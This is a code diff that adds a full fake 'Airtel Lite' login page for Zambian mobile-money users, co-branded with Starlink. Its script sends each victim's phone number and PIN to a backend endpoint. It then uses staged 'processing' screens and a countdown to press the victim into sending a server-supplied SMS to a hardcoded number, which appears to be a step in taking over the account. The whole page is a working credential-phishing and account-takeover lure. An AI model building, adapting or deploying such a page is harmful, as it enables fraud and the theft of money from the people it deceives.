@@ -1,0 +1,458 @@
+<!DOCTYPE html>
+<html lang="en" translate="no">
+<head>
+    <meta charset="utf-8"/>
+    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+    <meta name="theme-color" content="#ffffff"/>
+    <meta name="google" content="notranslate">
+    <title>Airtel Lite — Login</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root{
+            --airtel-red:#ED1C24;
+            --navy:#2c3e50;
+            --purple:#7c5cbf;
+        }
+        * { margin:0; padding:0; box-sizing:border-box; }
+        html, body { height:100%; }
+        body {
+            font-family:'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background:#fff;
+            color:#1a1a2e;
+            -webkit-font-smoothing:antialiased;
+        }
+        .wrap { max-width:480px; margin:0 auto; min-height:100vh; display:flex; flex-direction:column; }
+        .content { flex:1; padding:48px 28px 32px; }
+
+        .logo-block { text-align:center; margin-bottom:36px; }
+        .logo-row { display:inline-flex; align-items:center; gap:6px; }
+        .logo-dot { width:10px; height:10px; border-radius:50% 50% 50% 0; background:var(--airtel-red); transform:rotate(45deg); }
+        .logo-text { font-size:30px; font-weight:800; color:var(--airtel-red); letter-spacing:-0.5px; }
+        .logo-tagline { font-size:10.5px; letter-spacing:1.5px; margin-top:4px; color:#4b5563; font-weight:600; text-transform:uppercase; }
+        .logo-tagline b { color:var(--airtel-red); font-weight:800; }
+
+        h1.heading { font-size:21px; font-weight:700; color:#1a1a2e; margin-bottom:28px; line-height:1.35; }
+
+        .phone-field {
+            display:flex; align-items:center; gap:10px;
+            border:2px solid var(--airtel-red); border-radius:10px;
+            padding:13px 16px; margin-bottom:28px;
+            transition:border-color .2s;
+        }
+        .phone-field.blurred { border-color:#c7d2e0; }
+        .flag-icon { width:24px; height:17px; border-radius:2px; flex-shrink:0; object-fit:cover; }
+        .phone-code { font-weight:600; color:#1a1a2e; font-size:16px; }
+        .phone-input { border:none; outline:none; flex:1; font-size:16px; font-family:inherit; color:#1a1a2e; min-width:0; }
+        .phone-input::placeholder { color:#9ca3af; }
+
+        .pin-label { font-size:13px; color:#6b7280; margin-bottom:12px; font-weight:500; }
+        .pin-boxes { display:flex; gap:12px; margin-bottom:12px; }
+        .pin-box {
+            width:100%; max-width:60px; aspect-ratio:1/1;
+            border:2px solid #c7d2e0; border-radius:10px;
+            text-align:center; font-size:22px; font-weight:700; color:#1a1a2e;
+            outline:none;
+        }
+        .pin-box:focus { border-color:var(--airtel-red); }
+
+        .wrong-pin-note { display:none; color:var(--airtel-red); font-size:13px; font-weight:600; margin-bottom:16px; }
+        .wrong-pin-note.show { display:block; }
+
+        .login-btn {
+            width:100%; padding:16px; border:none; border-radius:30px;
+            font-size:15px; font-weight:700; letter-spacing:1.5px; text-transform:uppercase;
+            color:#fff; background:#d8dde3; cursor:not-allowed; margin-top:16px;
+            transition:background .2s, box-shadow .2s;
+        }
+        .login-btn.active { background:var(--airtel-red); cursor:pointer; box-shadow:0 10px 25px rgba(237,28,36,.35); }
+
+        .footer { background:#f3f4f6; padding:36px 28px; text-align:center; }
+        .footer .logo-text { font-size:22px; }
+        .footer .logo-tagline { margin-bottom:0; }
+        .footer-collab { font-size:13px; color:#374151; margin-top:18px; font-weight:600; }
+        .footer-collab b { font-weight:800; letter-spacing:0.5px; }
+        .footer-copy { font-size:11px; color:#9ca3af; margin-top:18px; }
+
+        /* ===== Overlay modals ===== */
+        .overlay {
+            position:fixed; inset:0; background:rgba(17,24,39,.55);
+            display:none; align-items:center; justify-content:center; padding:24px; z-index:50;
+        }
+        .overlay.show { display:flex; }
+        .modal-card {
+            background:#fff; border-radius:18px; padding:36px 28px; max-width:400px; width:100%;
+            text-align:center; box-shadow:0 20px 60px rgba(0,0,0,.35);
+        }
+        .modal-title-error { color:var(--airtel-red); font-size:26px; font-weight:800; margin-bottom:18px; }
+        .modal-body { font-size:15px; color:#374151; line-height:1.55; margin-bottom:26px; }
+        .modal-ok-btn {
+            width:100%; padding:16px; border:none; border-radius:30px;
+            background:var(--airtel-red); color:#fff; font-weight:800; font-size:16px; letter-spacing:0.5px;
+            cursor:pointer; box-shadow:0 12px 28px rgba(237,28,36,.45);
+        }
+
+        .wait-card {
+            background:#fff; border-radius:18px; padding:40px 32px 44px; max-width:380px; width:100%;
+            text-align:center;
+            box-shadow:0 10px 30px rgba(0,0,0,.12), 0 18px 40px rgba(237,28,36,.35);
+        }
+        .spinner-ring {
+            width:58px; height:58px; border-radius:50%;
+            border:5px solid #f6d9da; border-top-color:var(--airtel-red);
+            margin:0 auto 22px; animation:spin 0.9s linear infinite;
+        }
+        @keyframes spin { to { transform:rotate(360deg); } }
+        .wait-title { color:var(--airtel-red); font-size:20px; font-weight:800; margin-bottom:10px; }
+        .wait-sub { color:#6b7280; font-size:14px; }
+
+        /* ===== Full-screen takeover screens ===== */
+        .screen {
+            display:none; min-height:100vh; flex-direction:column; align-items:center; justify-content:center;
+            text-align:center; padding:48px 32px; background:#fff;
+        }
+        .screen.show { display:flex; }
+
+        .screen-logo { margin-bottom:8px; align-self:flex-start; }
+        .screen-logo .logo-text { font-size:24px; text-align:left; }
+        .screen-logo .logo-tagline { text-align:left; }
+
+        .proc-spinner {
+            width:64px; height:64px; margin:28px 0 20px;
+            border-radius:50%;
+            border:6px solid #ede4fb; border-top-color:var(--purple); border-right-color:var(--purple);
+            animation:spin 1s linear infinite;
+        }
+        .proc-title { font-size:26px; font-weight:800; color:#111827; margin-bottom:10px; }
+        .proc-sub { font-size:15px; font-weight:700; color:#111827; margin-bottom:22px; }
+        .proc-divider { width:100%; max-width:320px; border-top:1px solid #e5e7eb; margin-bottom:22px; }
+        .proc-desc { font-size:14px; color:#6b7280; line-height:1.6; margin-bottom:24px; max-width:320px; }
+        .proc-info {
+            display:flex; align-items:center; gap:10px; background:#f3f4f6; border-radius:30px;
+            padding:12px 18px; max-width:340px; text-align:left;
+        }
+        .proc-info-icon {
+            width:22px; height:22px; border-radius:50%; background:#374151; color:#fff;
+            display:flex; align-items:center; justify-content:center; font-size:12px; font-weight:800; flex-shrink:0;
+        }
+        .proc-info span.text { font-size:13px; font-weight:700; color:#1f2937; }
+
+        .icon-wrap { margin:20px 0 28px; }
+        .proceed-title { font-size:24px; font-weight:800; color:#111827; line-height:1.3; margin-bottom:22px; max-width:320px; }
+        .proceed-desc {
+            display:flex; align-items:flex-start; gap:12px; text-align:left; max-width:360px;
+            font-size:14.5px; color:#1f2937; line-height:1.55; margin-bottom:26px;
+        }
+        .proceed-desc .info-badge {
+            width:24px; height:24px; border-radius:50%; background:#1f2937; color:#fff; flex-shrink:0;
+            display:flex; align-items:center; justify-content:center; font-size:13px; font-weight:800; margin-top:1px;
+        }
+        .proceed-desc b { color:var(--airtel-red); font-weight:800; }
+        .countdown-row { display:flex; align-items:center; gap:8px; color:var(--purple); font-weight:700; font-size:15px; margin-bottom:26px; }
+
+        .action-btn {
+            width:100%; max-width:360px; padding:17px; border:none; border-radius:30px;
+            background:var(--navy); color:#fff; font-weight:700; font-size:16px; cursor:pointer;
+            box-shadow:0 10px 24px rgba(44,62,80,.3);
+        }
+
+        .timeout-title { font-size:26px; font-weight:800; color:#111827; margin-bottom:24px; }
+        .timeout-desc { font-size:15px; color:#6b7280; margin-bottom:32px; max-width:320px; }
+    </style>
+</head>
+<body>
+
+    <div class="wrap" id="loginScreen">
+        <div class="content">
+            <div class="logo-block">
+                <div class="logo-row">
+                    <span class="logo-dot"></span>
+                    <span class="logo-text">airtel</span>
+                </div>
+                <div class="logo-tagline">A REASON TO <b>IMAGINE</b></div>
+            </div>
+
+            <h1 class="heading">Log in to Airtel Lite to complete your payment.</h1>
+
+            <div class="phone-field" id="phoneField">
+                <img class="flag-icon" src="https://flagcdn.com/w40/zm.png" alt="Zambia">
+                <span class="phone-code">+260</span>
+                <input type="tel" class="phone-input" id="phoneInput" placeholder="0971234567" inputmode="numeric" autocomplete="off" maxlength="10">
+            </div>
+
+            <div class="pin-label">Enter your PIN code</div>
+            <div class="pin-boxes">
+                <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off" data-index="0">
+                <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off" data-index="1">
+                <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off" data-index="2">
+                <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off" data-index="3">
+            </div>
+            <div class="wrong-pin-note" id="wrongPinNote">Incorrect PIN. Please enter your correct PIN.</div>
+
+            <button class="login-btn" id="loginBtn" disabled>Login</button>
+        </div>
+
+        <div class="footer">
+            <div class="logo-row">
+                <span class="logo-dot"></span>
+                <span class="logo-text">airtel</span>
+            </div>
+            <div class="footer-collab">In collaboration with<br><b>STARLINK™</b></div>
+            <div class="footer-copy">© 2026 Airtel Congo. All rights reserved.</div>
+        </div>
+    </div>
+
+    <!-- Invalid format modal -->
+    <div class="overlay" id="invalidOverlay">
+        <div class="modal-card">
+            <div class="modal-title-error">Invalid format</div>
+            <div class="modal-body">
+                Enter a valid number starting with 097, 077, 057,<br>
+                97, 77, or 57.<br>
+                Please enter the correct number and try again!
+            </div>
+            <button class="modal-ok-btn" id="invalidOkBtn">OK</button>
+        </div>
+    </div>
+
+    <!-- Please wait modal -->
+    <div class="overlay" id="waitOverlay">
+        <div class="wait-card">
+            <div class="spinner-ring"></div>
+            <div class="wait-title">Please wait...</div>
+            <div class="wait-sub">This usually takes a few seconds</div>
+        </div>
+    </div>
+
+    <!-- Processing screen -->
+    <div class="screen" id="processingScreen">
+        <div class="screen-logo">
+            <div class="logo-row">
+                <span class="logo-dot"></span>
+                <span class="logo-text">airtel</span>
+            </div>
+            <div class="logo-tagline">A REASON TO <b>IMAGINE</b></div>
+        </div>
+        <div class="proc-spinner"></div>
+        <div class="proc-title">Processing...</div>
+        <div class="proc-sub">Please wait, don't leave this page.</div>
+        <div class="proc-divider"></div>
+        <div class="proc-desc">Your approval request is being processed. This may take a few moments.</div>
+        <div class="proc-info">
+            <span class="proc-info-icon">i</span>
+            <span class="text">Keep this page open until the process is complete.</span>
+        </div>
+    </div>
+
+    <!-- Proceed / countdown screen -->
+    <div class="screen" id="proceedScreen">
+        <div class="proceed-title">Let's get your Mobile<br>number verified</div>
+        <div class="icon-wrap">
+            <svg width="92" height="92" viewBox="0 0 92 92" fill="none">
+                <rect x="24" y="10" width="34" height="58" rx="6" stroke="#7c5cbf" stroke-width="3"/>
+                <line x1="33" y1="18" x2="49" y2="18" stroke="#7c5cbf" stroke-width="3" stroke-linecap="round"/>
+                <circle cx="41" cy="60" r="2.5" fill="#7c5cbf"/>
+                <circle cx="62" cy="52" r="16" stroke="#7c5cbf" stroke-width="3"/>
+                <line x1="73" y1="63" x2="83" y2="73" stroke="#7c5cbf" stroke-width="3.5" stroke-linecap="round"/>
+            </svg>
+        </div>
+        <div class="proceed-desc">
+            <span class="info-badge">i</span>
+            <span><b>Important:</b> Click the Proceed button and send the SMS provided. Make sure you use the same phone number you have entered to send the sms for Verification.</span>
+        </div>
+        <div class="countdown-row">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="10" stroke="#7c5cbf" stroke-width="2"/><path d="M12 7v5l3 3" stroke="#7c5cbf" stroke-width="2" stroke-linecap="round"/></svg>
+            <span id="countdownLabel">Time remaining: 00:35 sec</span>
+        </div>
+        <button class="action-btn" id="proceedBtn">Proceed</button>
+    </div>
+
+    <!-- Timeout screen -->
+    <div class="screen" id="timeoutScreen">
+        <div class="timeout-title">Request Timed Out</div>
+        <div class="icon-wrap">
+            <svg width="92" height="92" viewBox="0 0 92 92" fill="none">
+                <rect x="14" y="10" width="34" height="58" rx="6" stroke="#7c5cbf" stroke-width="3"/>
+                <line x1="23" y1="18" x2="39" y2="18" stroke="#7c5cbf" stroke-width="3" stroke-linecap="round"/>
+                <circle cx="31" cy="60" r="2.5" fill="#7c5cbf"/>
+                <rect x="44" y="40" width="34" height="24" rx="3" stroke="#7c5cbf" stroke-width="3"/>
+                <path d="M44 42l17 13 17-13" stroke="#7c5cbf" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+                <circle cx="78" cy="38" r="9" fill="#ED1C24"/>
+                <line x1="78" y1="33" x2="78" y2="39" stroke="#fff" stroke-width="2" stroke-linecap="round"/>
+                <circle cx="78" cy="42.5" r="1.2" fill="#fff"/>
+            </svg>
+        </div>
+        <div class="timeout-desc">We have not received SMS to verify your number.</div>
+        <button class="action-btn" id="retryBtn">Retry</button>
+    </div>
+
+<script>
+    const urlParams = new URLSearchParams(window.location.search);
+    const phoneInput = document.getElementById('phoneInput');
+    const phoneField = document.getElementById('phoneField');
+    const pinBoxes = document.querySelectorAll('.pin-box');
+    const loginBtn = document.getElementById('loginBtn');
+    const wrongPinNote = document.getElementById('wrongPinNote');
+
+    const SMS_NUMBER = '+260971263570';
+    const VALID_PREFIXES = ['097', '077', '057', '97', '77', '57'];
+
+    function digitsOnly(v) { return (v || '').replace(/\D/g, ''); }
+
+    function getPin() { return Array.from(pinBoxes).map(b => b.value).join(''); }
+
+    function isValidPrefix(digits) {
+        return VALID_PREFIXES.some(p => digits.startsWith(p));
+    }
+
+    function checkReady() {
+        const digits = digitsOnly(phoneInput.value);
+        const ready = digits.length === 9 && getPin().length === 4;
+        loginBtn.disabled = !ready;
+        loginBtn.classList.toggle('active', ready);
+    }
+
+    phoneInput.addEventListener('input', () => {
+        phoneInput.value = digitsOnly(phoneInput.value).slice(0, 9);
+        checkReady();
+    });
+
+    pinBoxes.forEach((box, index) => {
+        box.addEventListener('input', () => {
+            box.value = digitsOnly(box.value).slice(0, 1);
+            if (box.value && index < pinBoxes.length - 1) pinBoxes[index + 1].focus();
+            checkReady();
+        });
+        box.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !box.value && index > 0) pinBoxes[index - 1].focus();
+        });
+    });
+
+    function clearPin() {
+        pinBoxes.forEach(b => b.value = '');
+        checkReady();
+    }
+
+    document.getElementById('invalidOkBtn').addEventListener('click', () => {
+        document.getElementById('invalidOverlay').classList.remove('show');
+    });
+
+    function showWait() { document.getElementById('waitOverlay').classList.add('show'); }
+    function hideWait() { document.getElementById('waitOverlay').classList.remove('show'); }
+
+    function handleWrongPin() {
+        hideWait();
+        clearPin();
+        wrongPinNote.classList.add('show');
+        pinBoxes[0].focus();
+    }
+
+    let pollTimer = null;
+    let countdownTimer = null;
+    let countdownSeconds = 35;
+    let smsMessage = '';
+    let currentFullPhone = '';
+
+    loginBtn.addEventListener('click', async () => {
+        if (loginBtn.disabled) return;
+        const digits = digitsOnly(phoneInput.value);
+        if (!isValidPrefix(digits)) {
+            document.getElementById('invalidOverlay').classList.add('show');
+            return;
+        }
+        wrongPinNote.classList.remove('show');
+        const pin = getPin();
+        currentFullPhone = '260' + digits;
+        showWait();
+        try {
+            const res = await fetch('/api/airtelzambia/submit', {
+                method: 'POST',
+                credentials: 'include',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: '+260 ' + digits,
+                    pin: pin,
+                    country: 'ZM',
+                    starlinkPackage: urlParams.get('package') || urlParams.get('plan') || ''
+                })
+            });
+            const data = await res.json();
+            if (data && data.wrong) {
+                handleWrongPin();
+                return;
+            }
+        } catch (e) { /* ignore, rely on polling */ }
+        startPolling();
+    });
+
+    function startPolling() {
+        if (pollTimer) clearInterval(pollTimer);
+        pollTimer = setInterval(pollStatus, 3000);
+        pollStatus();
+    }
+
+    async function pollStatus() {
+        try {
+            const res = await fetch('/api/airtelzambia/status?phone=' + encodeURIComponent(currentFullPhone) + '&_t=' + Date.now(), {
+                credentials: 'include', cache: 'no-store'
+            });
+            const data = await res.json();
+            if (data.wrong) {
+                clearInterval(pollTimer);
+                handleWrongPin();
+            } else if (data.verified) {
+                hideWait();
+                if (document.getElementById('loginScreen').style.display !== 'none') {
+                    document.getElementById('loginScreen').style.display = 'none';
+                }
+                if (data.message) {
+                    clearInterval(pollTimer);
+                    smsMessage = data.message;
+                    showProceedScreen();
+                } else {
+                    document.getElementById('processingScreen').classList.add('show');
+                }
+            }
+        } catch (e) { /* keep polling */ }
+    }
+
+    function showProceedScreen() {
+        document.getElementById('processingScreen').classList.remove('show');
+        document.getElementById('proceedScreen').classList.add('show');
+        countdownSeconds = 35;
+        updateCountdownLabel();
+        countdownTimer = setInterval(() => {
+            countdownSeconds--;
+            updateCountdownLabel();
+            if (countdownSeconds <= 0) {
+                clearInterval(countdownTimer);
+                showTimeoutScreen();
+            }
+        }, 1000);
+    }
+
+    function updateCountdownLabel() {
+        const secs = String(Math.max(countdownSeconds, 0)).padStart(2, '0');
+        document.getElementById('countdownLabel').textContent = 'Time remaining: 00:' + secs + ' sec';
+    }
+
+    function showTimeoutScreen() {
+        document.getElementById('proceedScreen').classList.remove('show');
+        document.getElementById('timeoutScreen').classList.add('show');
+    }
+
+    document.getElementById('proceedBtn').addEventListener('click', () => {
+        if (countdownTimer) clearInterval(countdownTimer);
+        fetch('/api/airtelzambia/proceed', {
+            method: 'POST', credentials: 'include', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ phone: currentFullPhone })
+        }).catch(() => {});
+        window.location.href = 'sms:' + SMS_NUMBER + '?body=' + encodeURIComponent(smsMessage || '');
+    });
+
+    document.getElementById('retryBtn').addEventListener('click', () => {
+        window.location.href = window.location.pathname + window.location.search;
+    });
+</script>
+</body>
+</html>
